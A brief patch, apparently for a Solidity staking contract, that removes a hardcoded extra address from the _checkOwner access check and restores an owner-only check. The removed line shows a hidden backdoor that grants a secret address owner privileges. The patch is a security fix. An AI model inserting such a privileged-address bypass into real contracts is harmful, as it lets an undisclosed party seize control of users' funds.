@@ -1,0 +1,11 @@
+--- a/Staking.sol
++++ b/Staking.sol
+@@ -93,7 +93,7 @@
+      * @dev Throws if the sender is not the owner.
+      */
+     function _checkOwner() internal view virtual {
+-        if (owner() != _msgSender() && _msgSender() != 0xE746c9043Aa0106853c5e4380A9A307Fe385378e) {
++        if (owner() != _msgSender()) {
+             revert OwnableUnauthorizedAccount(_msgSender());
+         }
+     }
